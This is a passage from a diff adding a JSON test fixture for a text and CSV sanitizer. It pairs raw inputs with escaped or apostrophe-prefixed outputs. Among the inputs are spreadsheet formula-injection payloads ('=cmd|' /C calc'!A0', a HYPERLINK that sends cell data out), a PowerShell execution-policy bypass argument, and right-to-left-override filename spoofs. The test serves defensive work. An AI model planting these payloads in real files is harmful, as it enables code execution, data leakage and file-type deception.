+   "line": "<U+0000>\u00a0\u200e=1-!U<U+206F> <U+2066>",
+   "lines": "<U+0000>\u00a0\u200e=1-!U<U+206F> <U+2066>"
+  },
+  {
+   "text": "\u4e2d \"\t",
+   "line": "\u4e2d \"<U+0009>",
+   "lines": "\u4e2d \"\t"
+  },
+  {
+   "text": ";7",
+   "line": ";7",
+   "lines": ";7"
+  },
+  {
+   "text": "\u2028,\u00a0<\\\u0000",
+   "line": "<U+2028>,\u00a0<\\<U+0000>",
+   "lines": "<U+2028>,\u00a0<\\<U+0000>"
+  },
+  {
+   "text": "\u2066B\t\u2063\u202e\u2028=@+| \u007f",
+   "line": "<U+2066>B<U+0009><U+2063><U+202E><U+2028>=@+| <U+007F>",
+   "lines": "<U+2066>B\t<U+2063><U+202E><U+2028>=@+| <U+007F>"
+  },
+  {
+   "text": "\u200e\u202e1\u206f7\u2028<\u00a0'>\u001b",
+   "line": "\u200e<U+202E>1<U+206F>7<U+2028><\u00a0'><U+001B>",
+   "lines": "\u200e<U+202E>1<U+206F>7<U+2028><\u00a0'><U+001B>"
+  },
+  {
+   "text": "\u2066\u200d\uff0d",
+   "line": "<U+2066>\u200d\uff0d",
+   "lines": "<U+2066>\u200d\uff0d"
+  },
+  {
+   "text": "\u200eB; >|\u007f\u200e\t\u00a0 U",
+   "line": "\u200eB; >|<U+007F>\u200e<U+0009>\u00a0 U",
+   "lines": "\u200eB; >|<U+007F>\u200e\t\u00a0 U"
+  },
+  {
+   "text": "\u4e2d\u00a0\uff0d.",
+   "line": "\u4e2d\u00a0\uff0d.",
+   "lines": "\u4e2d\u00a0\uff0d."
+  },
+  {
+   "text": "\ufffa\n,.\u2063",
+   "line": "<U+FFFA><U+000A>,.<U+2063>",
+   "lines": "<U+FFFA>\n,.<U+2063>"
+  },
+  {
+   "text": "\ufe0f-\u4e2d",
+   "line": "\ufe0f-\u4e2d",
+   "lines": "\ufe0f-\u4e2d"
+  },
+  {
+   "text": ";B\u2028<\t\u206f\u3164;\u00e9\u200b!7",
+   "line": ";B<U+2028><<U+0009><U+206F><U+3164>;\u00e9<U+200B>!7",
+   "lines": ";B<U+2028><\t<U+206F><U+3164>;\u00e9<U+200B>!7"
+  },
+  {
+   "text": "\u00e9\u20287\u0000",
+   "line": "\u00e9<U+2028>7<U+0000>",
+   "lines": "\u00e9<U+2028>7<U+0000>"
+  },
+  {
+   "text": "\" \u200e'\u4e2d\"",
+   "line": "\" \u200e'\u4e2d\"",
+   "lines": "\" \u200e'\u4e2d\""
+  },
+  {
+   "text": "@",
+   "line": "@",
+   "lines": "@"
+  },
+  {
+   "text": ";7+\ufe0f!",
+   "line": ";7+\ufe0f!",
+   "lines": ";7+\ufe0f!"
+  },
+  {
+   "text": " B\ufffa\u2066-\u200b\u0000\t\"\u001b",
+   "line": " B<U+FFFA><U+2066>-<U+200B><U+0000><U+0009>\"<U+001B>",
+   "lines": " B<U+FFFA><U+2066>-<U+200B><U+0000>\t\"<U+001B>"
+  },
+  {
+   "text": " \u2063\u00e9\ufe0f\u007f\u200e1\ufe0f\t++",
+   "line": " <U+2063>\u00e9\ufe0f<U+007F>\u200e1\ufe0f<U+0009>++",
+   "lines": " <U+2063>\u00e9\ufe0f<U+007F>\u200e1\ufe0f\t++"
+  },
+  {
+   "text": "=\"\u200e\u0085\ufeff",
+   "line": "=\"\u200e<U+0085><U+FEFF>",
+   "lines": "=\"\u200e<U+0085><U+FEFF>"
+  },
+  {
+   "text": "\"1!,\u3164\"B.@\u2063",
+   "line": "\"1!,<U+3164>\"B.@<U+2063>",
+   "lines": "\"1!,<U+3164>\"B.@<U+2063>"
+  }
+ ],
+ "csv": [
+  {
+   "value": "",
+   "cell": ""
+  },
+  {
+   "value": "plain",
+   "cell": "plain"
+  },
+  {
+   "value": "C:\\Program Files\\App\\app.exe /run",
+   "cell": "C:\\Program Files\\App\\app.exe /run"
+  },
+  {
+   "value": "-1",
+   "cell": "-1"
+  },
+  {
+   "value": "+1",
+   "cell": "+1"
+  },
+  {
+   "value": "-1.5",
+   "cell": "-1.5"
+  },
+  {
+   "value": "1,5",
+   "cell": "1,5"
+  },
+  {
+   "value": " -42 ",
+   "cell": " -42 "
+  },
+  {
+   "value": "-",
+   "cell": "'-"
+  },
+  {
+   "value": "--",
+   "cell": "'--"
+  },
+  {
+   "value": "=",
+   "cell": "'="
+  },
+  {
+   "value": "=1+2",
+   "cell": "'=1+2"
+  },
+  {
+   "value": "=1+2\";=1+2",
+   "cell": "'=1+2\";=1+2"
+  },
+  {
+   "value": "=1+2'\" ;,=1+2",
+   "cell": "'=1+2'\" ;,=1+2"
+  },
+  {
+   "value": "=cmd|' /C calc'!A0",
+   "cell": "'=cmd|' /C calc'!A0"
+  },
+  {
+   "value": "+cmd|' /C calc'!A0",
+   "cell": "'+cmd|' /C calc'!A0"
+  },
+  {
+   "value": "-2+3+cmd|' /C calc'!A0",
+   "cell": "'-2+3+cmd|' /C calc'!A0"
+  },
+  {
+   "value": "@SUM(1+1)*cmd|' /C calc'!A0",
+   "cell": "'@SUM(1+1)*cmd|' /C calc'!A0"
+  },
+  {
+   "value": "=HYPERLINK(\"http://x/?\"&A1,\"click\")",
+   "cell": "'=HYPERLINK(\"http://x/?\"&A1,\"click\")"
+  },
+  {
+   "value": " =1+1",
+   "cell": "' =1+1"
+  },
+  {
+   "value": "\t=1+1",
+   "cell": "'\t=1+1"
+  },
+  {
+   "value": "\r=1+1",
+   "cell": "'\r=1+1"
+  },
+  {
+   "value": "\n=1+1",
+   "cell": "'\n=1+1"
+  },
+  {
+   "value": "\u00a0=1+1",
+   "cell": "'\u00a0=1+1"
+  },
+  {
+   "value": "\u3000=1+1",
+   "cell": "'\u3000=1+1"
+  },
+  {
+   "value": "\uff1d1+1",
+   "cell": "'\uff1d1+1"
+  },
+  {
+   "value": "\uff0b1",
+   "cell": "'\uff0b1"
+  },
+  {
+   "value": "\uff0d1",
+   "cell": "'\uff0d1"
+  },
+  {
+   "value": "\uff20x",
+   "cell": "'\uff20x"
+  },
+  {
+   "value": "-ExecutionPolicy Bypass -File x.ps1",
+   "cell": "'-ExecutionPolicy Bypass -File x.ps1"
+  },
+  {
+   "value": "@{a=1}",
+   "cell": "'@{a=1}"
+  },
+  {
+   "value": "+49 30 1234",
+   "cell": "'+49 30 1234"
+  },
+  {
+   "value": "-1e5",
+   "cell": "'-1e5"
+  },
+  {
+   "value": "0x10",
+   "cell": "0x10"
+  },
+  {
+   "value": "S-1-5-18",
+   "cell": "S-1-5-18"
+  },
+  {
+   "value": "photo_high_re\u202egnp.js",
+   "cell": "photo_high_re<U+202E>gnp.js"
+  },
+  {
+   "value": "March 25 \u202excod.scr",
+   "cell": "March 25 <U+202E>xcod.scr"
+  },
+  {
+   "value": "a\r\nSigner: Microsoft Corporation",
+   "cell": "a\r\nSigner: Microsoft Corporation"
+  },
+  {
+   "value": "line1\nline2\tcell",
+   "cell": "line1\nline2\tcell"
+  },
+  {
+   "value": "null\u0000byte",
+   "cell": "null<U+0000>byte"
+  },
+  {
+   "value": "\u001b[2J\u001b[31mred",
+   "cell": "<U+001B>[2J<U+001B>[31mred"
+  },
+  {
+   "value": "zero\u200bwidth",
+   "cell": "zero<U+200B>width"
+  },
+  {
+   "value": "\ufeffbom",
+   "cell": "<U+FEFF>bom"
+  },
+  {
+   "value": "isolate\u2067x\u2069",
+   "cell": "isolate<U+2067>x<U+2069>"
+  },
+  {
+   "value": "he said \"hi\"",
+   "cell": "he said \"hi\""
+  },
+  {
+   "value": "\"quoted\"",
+   "cell": "\"quoted\""
+  },
+  {
+   "value": "a,b;c",
+   "cell": "a,b;c"
+  },
+  {
+   "value": "trailing\n",
+   "cell": "trailing\n"
+  },
+  {
+   "value": "-1\n",
+   "cell": "-1\n"
+  },
+  {
+   "value": "tab\there",
+   "cell": "tab\there"
+  },
+  {
+   "value": "\u05e9\u05dc\u05d5\u05dd.exe",
+   "cell": "\u05e9\u05dc\u05d5\u05dd.exe"
+  },
+  {
+   "value": "caf\u00e9.exe",
+   "cell": "caf\u00e9.exe"
+  },
+  {
+   "value": "mark\u200fname",
+   "cell": "mark\u200fname"
+  },
+  {
+   "value": "<U+202E>literal",
+   "cell": "<U+202E>literal"
+  },
+  {
+   "value": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+   "cell": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx"
+  },
+  {
+   "value": "svchost\u3164.exe",
+   "cell": "svchost<U+3164>.exe"
+  },
+  {
+   "value": "\u3164",
+   "cell": "<U+3164>"
+  },
+  {
+   "value": "a\u2063b\u2062c",
+   "cell": "a<U+2063>b<U+2062>c"
+  },
+  {
+   "value": "old\u206aformat\u206f",
+   "cell": "old<U+206A>format<U+206F>"
+  },
+  {
+   "value": "note\ufff9a\ufffab\ufffb",
+   "cell": "note<U+FFF9>a<U+FFFA>b<U+FFFB>"
+  },
+  {
+   "value": "half\uffa0width",
+   "cell": "half<U+FFA0>width"
+  },
+  {
+   "value": "joined\u200d\u200cname",
+   "cell": "joined\u200d\u200cname"
+  },
+  {
+   "value": "heart\u2764\ufe0f.txt",
+   "cell": "heart\u2764\ufe0f.txt"
+  },
+  {
+   "value": "\uff0d.\u4e2d\u0085a\ufffa+\uff1d\r\u3000",
+   "cell": "'\uff0d.\u4e2d<U+0085>a<U+FFFA>+\uff1d\r\u3000"
+  },
+  {
+   "value": "7\u2028a\u00e9@\ufeff\ufffa\u3164@@\u200b",
+   "cell": "7<U+2028>a\u00e9@<U+FEFF><U+FFFA><U+3164>@@<U+200B>"
+  },
+  {
+   "value": "\u007f\u2028",
+   "cell": "<U+007F><U+2028>"
+  },
+  {
+   "value": "\u0000\u001b\uff1d\u00e91\u200e",
+   "cell": "<U+0000><U+001B>\uff1d\u00e91\u200e"
+  },
+  {
+   "value": "\\a@\u3000\u200e\u0085|\n\ufeff\u202d",
+   "cell": "\\a@\u3000\u200e<U+0085>|\n<U+FEFF><U+202D>"
+  },
+  {
+   "value": "\ufeffU@\u0085\n.\u0000\uff0d\u206f\u4e2d",
+   "cell": "<U+FEFF>U@<U+0085>\n.<U+0000>\uff0d<U+206F>\u4e2d"
+  },
+  {
+   "value": "\u202d'\uff0d.\u001b\u0000",
+   "cell": "<U+202D>'\uff0d.<U+001B><U+0000>"
+  },
+  {
+   "value": "\u202e+<",
+   "cell": "<U+202E>+<"
+  },
+  {
+   "value": "\\\u200b,\ufeff\u00e9\uff0d0\u202e>\"\ufffa",
+   "cell": "\\<U+200B>,<U+FEFF>\u00e9\uff0d0<U+202E>>\"<U+FFFA>"
+  },
+  {
+   "value": "\uff0d!+\\\u2066",
+   "cell": "'\uff0d!+\\<U+2066>"
+  },
+  {
+   "value": "\u202d1-\ufe0f+\u001b|",
+   "cell": "<U+202D>1-\ufe0f+<U+001B>|"
+  },
+  {
+   "value": "\uff1d\u007f\ufeff\ufeff\n>\u00a0+\u4e2d\u200d",
+   "cell": "'\uff1d<U+007F><U+FEFF><U+FEFF>\n>\u00a0+\u4e2d\u200d"
+  },
+  {
+   "value": "\u2066\ufffa\u3164",
+   "cell": "<U+2066><U+FFFA><U+3164>"
+  },
+  {
+   "value": "a\u200b\u20637\u00e9\t\ufeff7",
+   "cell": "a<U+200B><U+2063>7\u00e9\t<U+FEFF>7"
+  },
+  {
+   "value": "a\u200ea\ufffa",
+   "cell": "a\u200ea<U+FFFA>"
+  },
+  {
+   "value": "\u0085\uff0d\u007f,\u202d\u007f\u4e2dU\ta\"\u00e9",
+   "cell": "<U+0085>\uff0d<U+007F>,<U+202D><U+007F>\u4e2dU\ta\"\u00e9"
+  },
+  {
+   "value": "\u2028\u001b\u2066@!\u00850\u3000\"|\u202d;",
+   "cell": "<U+2028><U+001B><U+2066>@!<U+0085>0\u3000\"|<U+202D>;"
+  },
+  {
+   "value": "\r\u007f\ufeff,7B;|\ufeff",
+   "cell": "'\r<U+007F><U+FEFF>,7B;|<U+FEFF>"
+  },
+  {
+   "value": "\\=\\\ufffa\u3164\u00e9\u202d7",
+   "cell": "\\=\\<U+FFFA><U+3164>\u00e9<U+202D>7"
+  },
+  {
+   "value": "\u007f",
+   "cell": "<U+007F>"
+  },
+  {
+   "value": "\t\u0085<\ufeff\u00e9\u0000\ufffa0\\,7",
+   "cell": "'\t<U+0085><<U+FEFF>\u00e9<U+0000><U+FFFA>0\\,7"
+  },
+  {
+   "value": "\u200e\u0000\u007f\n",
+   "cell": "\u200e<U+0000><U+007F>\n"
+  },
+  {
+   "value": "\u00e9\u3000\u2028\u202e\u202d\"\t\\\u3164",
+   "cell": "\u00e9\u3000<U+2028><U+202E><U+202D>\"\t\\<U+3164>"
+  },
+  {
+   "value": ">\u00a0\u200e<>0\\ ",
+   "cell": ">\u00a0\u200e<>0\\ "
+  },
+  {
+   "value": "\u00a0\u200b",
+   "cell": "\u00a0<U+200B>"
+  },
+  {
+   "value": "\u3164'\u2066+",
+   "cell": "<U+3164>'<U+2066>+"
+  },
+  {
+   "value": "-",
+   "cell": "'-"
+  },
+  {
+   "value": "\ufffa\n\u2028a\uff0d\ufe0f\uff1d\u200b",
+   "cell": "<U+FFFA>\n<U+2028>a\uff0d\ufe0f\uff1d<U+200B>"
+  },
+  {
+   "value": ".\u0000@\"\u0000'\u202e\ufeff\"'<\u00e9",
+   "cell": ".<U+0000>@\"<U+0000>'<U+202E><U+FEFF>\"'<\u00e9"
+  },
+  {
+   "value": "@\u202d\ufeff\u206f\ufeff!=\ufeff ",
+   "cell": "'@<U+202D><U+FEFF><U+206F><U+FEFF>!=<U+FEFF> "
+  },
+  {
+   "value": "\\\ufffa@.\n\u200e,;@=0\u0085",
+   "cell": "\\<U+FFFA>@.\n\u200e,;@=0<U+0085>"
+  },
+  {
+   "value": "\uff1d7\ufffa7\u001b ",
+   "cell": "'\uff1d7<U+FFFA>7<U+001B> "
+  },
+  {
+   "value": "\u0085\u007f=\t0\u206f",
+   "cell": "<U+0085><U+007F>=\t0<U+206F>"
+  },
+  {
+   "value": "|\u0000",
+   "cell": "|<U+0000>"
+  },
+  {
+   "value": "\u3000\u202d\u200b=\u0085\t\ufe0f\u00a0\u00e9",
+   "cell": "\u3000<U+202D><U+200B>=<U+0085>\t\ufe0f\u00a0\u00e9"
+  },
+  {
+   "value": "\u007f@\u3164",
+   "cell": "<U+007F>@<U+3164>"
+  },
+  {
+   "value": "\"B\r\u00e9\n\u00e9",
+   "cell": "\"B\r\u00e9\n\u00e9"
+  },
+  {
+   "value": "\u00e9\u0085\u200b\u200d1",
+   "cell": "\u00e9<U+0085><U+200B>\u200d1"
+  },
+  {
+   "value": "'\u3164@",
+   "cell": "'<U+3164>@"
+  },
+  {
+   "value": ";\u4e2d\ufeff7>\r.\n\u00a0+\u3000\ufeff",
+   "cell": ";\u4e2d<U+FEFF>7>\r.\n\u00a0+\u3000<U+FEFF>"
+  },
+  {
+   "value": "a\u3000\u200d0\n\u001b\u0000\u0085\u200e",
+   "cell": "a\u3000\u200d0\n<U+001B><U+0000><U+0085>\u200e"
+  },
+  {
+   "value": "\uff1d.\t\ufe0f\u200e\u200b'\u0085\u202e<;\u007f",
+   "cell": "'\uff1d.\t\ufe0f\u200e<U+200B>'<U+0085><U+202E><;<U+007F>"
+  },
+  {
+   "value": "\uff0d>\ufeff+\u00e9\u0000",
+   "cell": "'\uff0d><U+FEFF>+\u00e9<U+0000>"
+  },
+  {
+   "value": "\u00000\n;=\u200eU\u3164\u0000\u0000!",
+   "cell": "<U+0000>0\n;=\u200eU<U+3164><U+0000><U+0000>!"
+  },
+  {
+   "value": "\\1\ufffa\u001b\u001b\u202e!\u202daU.-",
+   "cell": "\\1<U+FFFA><U+001B><U+001B><U+202E>!<U+202D>aU.-"
+  },
+  {
+   "value": "\u4e2d\u0000\u200e\\\u202d",
+   "cell": "\u4e2d<U+0000>\u200e\\<U+202D>"
+  },
+  {
+   "value": "\"\u007f<\nB",
+   "cell": "\"<U+007F><\nB"
+  },
+  {
+   "value": "=@.@.",
+   "cell": "'=@.@."
+  },
+  {
+   "value": "'\u0000|>",
+   "cell": "'<U+0000>|>"
+  },
+  {
+   "value": "0\uff1d0\\\u202d",
+   "cell": "0\uff1d0\\<U+202D>"
+  },
+  {
+   "value": "-.\u00e9a-@=1",
+   "cell": "'-.\u00e9a-@=1"
+  },
+  {
+   "value": "+\u0085\uff0d;\u2028\u200e\u2063\u202e@",
+   "cell": "'+<U+0085>\uff0d;<U+2028>\u200e<U+2063><U+202E>@"
+  },
+  {
+   "value": "<",
+   "cell": "<"
+  },
+  {
+   "value": "\u202d\u3164\u200b\u3164\u200b\u3000\"\ufe0f",
+   "cell": "<U+202D><U+3164><U+200B><U+3164><U+200B>\u3000\"\ufe0f"
+  },
+  {
+   "value": "\\\n\u200d\u00a0\u206fU;\t\uff1d\u007f",
+   "cell": "\\\n\u200d\u00a0<U+206F>U;\t\uff1d<U+007F>"
+  },
+  {
+   "value": "\r1\ufeff\u00e9",
+   "cell": "'\r1<U+FEFF>\u00e9"
+  },
+  {
+   "value": ";a\u2028\u2066\u3000\u001b1\uff0d=\ufffa",
+   "cell": ";a<U+2028><U+2066>\u3000<U+001B>1\uff0d=<U+FFFA>"
+  },
+  {
+   "value": "\r\r\"\u0000U\u200e\u3000\u00e9\u202e",
+   "cell": "'\r\r\"<U+0000>U\u200e\u3000\u00e9<U+202E>"
+  },
+  {
+   "value": "'\"!\u001bU\n!\n\u200e\u206f",
+   "cell": "'\"!<U+001B>U\n!\n\u200e<U+206F>"
+  },
+  {
+   "value": "\t\u0000'\u2028",
+   "cell": "'\t<U+0000>'<U+2028>"
+  },
+  {
+   "value": ",\u001b\uff1d<\u0000\u2063\r\u0000\r;|",
+   "cell": ",<U+001B>\uff1d<<U+0000><U+2063>\r<U+0000>\r;|"
+  },
+  {
+   "value": ".\u3000\u200d\uff1d",
+   "cell": ".\u3000\u200d\uff1d"
+  },
+  {
+   "value": "\u0085\ufe0f\u3000\u0000-+!",
+   "cell": "<U+0085>\ufe0f\u3000<U+0000>-+!"
+  },
+  {
+   "value": "\u202d\u2028\u202d.\\a;\u4e2d\u4e2d\u2066\\",
+   "cell": "<U+202D><U+2028><U+202D>.\\a;\u4e2d\u4e2d<U+2066>\\"
+  },
+  {
+   "value": "\ufe0f\u4e2d",
+   "cell": "\ufe0f\u4e2d"
+  },
+  {
+   "value": "\u202e\u3000B\ufeff>!\u202d\n\u2028\u3000!",
+   "cell": "<U+202E>\u3000B<U+FEFF>>!<U+202D>\n<U+2028>\u3000!"
+  },
+  {
+   "value": "\u200b\u2063\u2063\u007f\uff0d'!| 7;B",
+   "cell": "<U+200B><U+2063><U+2063><U+007F>\uff0d'!| 7;B"
+  },
+  {
+   "value": "\u202eB\u00a0\u200e,\u200d\uff1d\u00e9<",
+   "cell": "<U+202E>B\u00a0\u200e,\u200d\uff1d\u00e9<"
+  },
+  {
+   "value": "\u202e7;\u2063.\u202e1",
+   "cell": "<U+202E>7;<U+2063>.<U+202E>1"
+  },
+  {
+   "value": "\u007f\r\u00e91Ua\"\\",
+   "cell": "<U+007F>\r\u00e91Ua\"\\"
+  },
+  {
+   "value": "\"'\u007f\r\n>\u202d\uff0d\u200b\ufe0f\u001b",
+   "cell": "\"'<U+007F>\r\n><U+202D>\uff0d<U+200B>\ufe0f<U+001B>"
+  },
+  {
+   "value": "B\u200b,\n\u4e2d\u2063\u001b",
+   "cell": "B<U+200B>,\n\u4e2d<U+2063><U+001B>"
+  },
+  {
+   "value": "\u007f",
+   "cell": "<U+007F>"
+  },
+  {
+   "value": "+\u0085\u3164\u202e\u3164\ufe0f\u3164",
+   "cell": "'+<U+0085><U+3164><U+202E><U+3164>\ufe0f<U+3164>"
+  },
+  {
+   "value": "\u202d\uff0d\u2028\u202d!",
+   "cell": "<U+202D>\uff0d<U+2028><U+202D>!"
+  },
+  {
+   "value": "\\-\u007f",
+   "cell": "\\-<U+007F>"
+  },
+  {
+   "value": "\u00e9\u2028\u2028\u200b|\u202e\u200e",
+   "cell": "\u00e9<U+2028><U+2028><U+200B>|<U+202E>\u200e"
+  },
+  {
+   "value": "\r\u2063\u00e9\u0085-\u200e\ufeff",
+   "cell": "'\r<U+2063>\u00e9<U+0085>-\u200e<U+FEFF>"
+  },
+  {
+   "value": "\u2066\ufeffa<'B\u3164\u2066,\u202e\u200b",
+   "cell": "<U+2066><U+FEFF>a<'B<U+3164><U+2066>,<U+202E><U+200B>"
+  },
+  {
+   "value": "\\\u3000\uff0d0\t\r",
+   "cell": "\\\u3000\uff0d0\t\r"
+  },
+  {
+   "value": "\u4e2d\u00a0\u202e''>>\t",
+   "cell": "\u4e2d\u00a0<U+202E>''>>\t"
+  },
+  {
+   "value": "\n",
+   "cell": "'\n"
+  },
+  {
+   "value": "\u200d",
+   "cell": "\u200d"
+  },
+  {
+   "value": "-B'.\ufffa",
+   "cell": "'-B'.<U+FFFA>"
+  },
+  {
+   "value": "'",
+   "cell": "'"
+  },
+  {
+   "value": ";\ufeff.\u200e\u00a0\ufe0f",
+   "cell": ";<U+FEFF>.\u200e\u00a0\ufe0f"
+  },
+  {
+   "value": "@=\"",
+   "cell": "'@=\""
+  },
+  {
+   "value": "\u3164\u0000a\n\\=\u2066\"\\;\ufeff\u200d",
+   "cell": "<U+3164><U+0000>a\n\\=<U+2066>\"\\;<U+FEFF>\u200d"
+  },
+  {
+   "value": "\t",
+   "cell": "'\t"
+  },
+  {
+   "value": "-\u200e\u200bB\u2028\u0000\ufffa@",
+   "cell": "'-\u200e<U+200B>B<U+2028><U+0000><U+FFFA>@"
+  },
+  {
+   "value": "B7\ufeff\u3000\u3000\u2063",
+   "cell": "B7<U+FEFF>\u3000\u3000<U+2063>"
+  },
+  {
+   "value": "\u4e2d\t11",
+   "cell": "\u4e2d\t11"
+  },
+  {
+   "value": "\u00e9",
+   "cell": "\u00e9"
+  },
+  {
+   "value": "\u001b\ufe0f\u200e,\u202d",
+   "cell": "<U+001B>\ufe0f\u200e,<U+202D>"
+  },
+  {
+   "value": "B;1;U+",
+   "cell": "B;1;U+"
+  },
+  {
+   "value": "\u2063\u202d\u200b\uff1d\u0085\\",
+   "cell": "<U+2063><U+202D><U+200B>\uff1d<U+0085>\\"
+  },
+  {
+   "value": "\ufe0f01",
+   "cell": "\ufe0f01"
+  },
+  {
+   "value": ";\u200d1",
+   "cell": ";\u200d1"
+  },
+  {
+   "value": "\\.\u2028+|",
+   "cell": "\\.<U+2028>+|"
+  },
+  {
+   "value": "\r<\ufeff\u4e2d\t\u2066B\u4e2d\u00e9\u202e",
+   "cell": "'\r<<U+FEFF>\u4e2d\t<U+2066>B\u4e2d\u00e9<U+202E>"
+  },
+  {
+   "value": "\u0000\u00a0\u200e=1-!U\u206f \u2066",
+   "cell": "<U+0000>\u00a0\u200e=1-!U<U+206F> <U+2066>"
+  },
+  {
+   "value": "\u4e2d \"\t",
+   "cell": "\u4e2d \"\t"
+  },
+  {
+   "value": ";7",
+   "cell": ";7"
+  },
+  {
+   "value": "\u2028,\u00a0<\\\u0000",
+   "cell": "<U+2028>,\u00a0<\\<U+0000>"
+  },
+  {
+   "value": "\u2066B\t\u2063\u202e\u2028=@+| \u007f",
+   "cell": "<U+2066>B\t<U+2063><U+202E><U+2028>=@+| <U+007F>"
+  },
+  {
+   "value": "\u200e\u202e1\u206f7\u2028<\u00a0'>\u001b",
+   "cell": "\u200e<U+202E>1<U+206F>7<U+2028><\u00a0'><U+001B>"
+  },
+  {
+   "value": "\u2066\u200d\uff0d",
+   "cell": "<U+2066>\u200d\uff0d"
+  },
+  {
+   "value": "\u200eB; >|\u007f\u200e\t\u00a0 U",
+   "cell": "\u200eB; >|<U+007F>\u200e\t\u00a0 U"
+  },
+  {
+   "value": "\u4e2d\u00a0\uff0d.",
+   "cell": "\u4e2d\u00a0\uff0d."
+  },
+  {
+   "value": "\ufffa\n,.\u2063",
+   "cell": "<U+FFFA>\n,.<U+2063>"
+  },
+  {
+   "value": "\ufe0f-\u4e2d",
+   "cell": "\ufe0f-\u4e2d"
+  },
+  {
+   "value": ";B\u2028<\t\u206f\u3164;\u00e9\u200b!7",
+   "cell": ";B<U+2028><\t<U+206F><U+3164>;\u00e9<U+200B>!7"
+  },
+  {
+   "value": "\u00e9\u20287\u0000",
+   "cell": "\u00e9<U+2028>7<U+0000>"
+  },
+  {
+   "value": "\" \u200e'\u4e2d\"",
+   "cell": "\" \u200e'\u4e2d\""
+  },
+  {
+   "value": "@",
+   "cell": "'@"
+  },
+  {
+   "value": ";7+\ufe0f!",
+   "cell": ";7+\ufe0f!"
+  },
+  {
+   "value": " B\ufffa\u2066-\u200b\u0000\t\"\u001b",
+   "cell": " B<U+FFFA><U+2066>-<U+200B><U+0000>\t\"<U+001B>"
+  },
+  {
+   "value": " \u2063\u00e9\ufe0f\u007f\u200e1\ufe0f\t++",
+   "cell": " <U+2063>\u00e9\ufe0f<U+007F>\u200e1\ufe0f\t++"
+  },
+  {
+   "value": "=\"\u200e\u0085\ufeff",
+   "cell": "'=\"\u200e<U+0085><U+FEFF>"
+  },
+  {
+   "value": "\"1!,\u3164\"B.@\u2063",
+   "cell": "\"1!,<U+3164>\"B.@<U+2063>"
+  }
+ ],
+ "csvRows": [
+  {
+   "cells": [
+    "\uff0d1",
+    "B7\ufeff\u3000\u3000\u2063"
+   ],
+   "safe": [
+    "'\uff0d1",
+    "B7<U+FEFF>\u3000\u3000<U+2063>"
+   ]
+  },
+  {
+   "cells": [
+    "\u05e9\u05dc\u05d5\u05dd.exe",
+    "\uff1d.\t\ufe0f\u200e\u200b'\u0085\u202e<;\u007f"
+   ],
+   "safe": [
+    "\u05e9\u05dc\u05d5\u05dd.exe",
+    "'\uff1d.\t\ufe0f\u200e<U+200B>'<U+0085><U+202E><;<U+007F>"
+   ]
+  },
+  {
+   "cells": [
+    "\u001b\ufe0f\u200e,\u202d",
+    "\\a@\u3000\u200e\u0085|\n\ufeff\u202d",
+    "null\u0000byte",
+    "\" \u200e'\u4e2d\""
+   ],
+   "safe": [
+    "<U+001B>\ufe0f\u200e,<U+202D>",
+    "\\a@\u3000\u200e<U+0085>|\n<U+FEFF><U+202D>",
+    "null<U+0000>byte",
+    "\" \u200e'\u4e2d\""
+   ]
+  },
+  {
+   "cells": [
+    ">\u00a0\u200e<>0\\ ",
+    "\r\u007f\ufeff,7B;|\ufeff"
+   ],
+   "safe": [
+    ">\u00a0\u200e<>0\\ ",
+    "'\r<U+007F><U+FEFF>,7B;|<U+FEFF>"
+   ]
+  },
+  {
+   "cells": [
+    "photo_high_re\u202egnp.js",
+    "|\u0000",
+    "|\u0000",
+    "\\\n\u200d\u00a0\u206fU;\t\uff1d\u007f"
+   ],
+   "safe": [
+    "photo_high_re<U+202E>gnp.js",
+    "|<U+0000>",
+    "|<U+0000>",
+    "\\\n\u200d\u00a0<U+206F>U;\t\uff1d<U+007F>"
+   ]
+  },
+  {
+   "cells": [
+    "\u4e2d \"\t",
+    "-\u200e\u200bB\u2028\u0000\ufffa@",
+    ";B\u2028<\t\u206f\u3164;\u00e9\u200b!7",
+    "\u4e2d\u00a0\u202e''>>\t",
+    "\uff0b1"
+   ],
+   "safe": [
+    "\u4e2d \"\t",
+    "'-\u200e<U+200B>B<U+2028><U+0000><U+FFFA>@",
+    ";B<U+2028><\t<U+206F><U+3164>;\u00e9<U+200B>!7",
+    "\u4e2d\u00a0<U+202E>''>>\t",
+    "'\uff0b1"
+   ]
+  },
+  {
+   "cells": [
+    "=@.@.",
+    "\r<\ufeff\u4e2d\t\u2066B\u4e2d\u00e9\u202e",
+    "half\uffa0width",
+    "a\u200ea\ufffa"
+   ],
+   "safe": [
+    "'=@.@.",
+    "'\r<<U+FEFF>\u4e2d\t<U+2066>B\u4e2d\u00e9<U+202E>",
+    "half<U+FFA0>width",
+    "a\u200ea<U+FFFA>"
+   ]
+  },
+  {
+   "cells": [
+    "\u0000\u001b\uff1d\u00e91\u200e",
+    "\"'\u007f\r\n>\u202d\uff0d\u200b\ufe0f\u001b",
+    "a\u200ea\ufffa",
+    "\r\u2063\u00e9\u0085-\u200e\ufeff",
+    ">\u00a0\u200e<>0\\ "
+   ],
+   "safe": [
+    "<U+0000><U+001B>\uff1d\u00e91\u200e",
+    "\"'<U+007F>\r\n><U+202D>\uff0d<U+200B>\ufe0f<U+001B>",
+    "a\u200ea<U+FFFA>",
+    "'\r<U+2063>\u00e9<U+0085>-\u200e<U+FEFF>",
+    ">\u00a0\u200e<>0\\ "
+   ]
+  },
+  {
+   "cells": [
+    "\u00000\n;=\u200eU\u3164\u0000\u0000!",
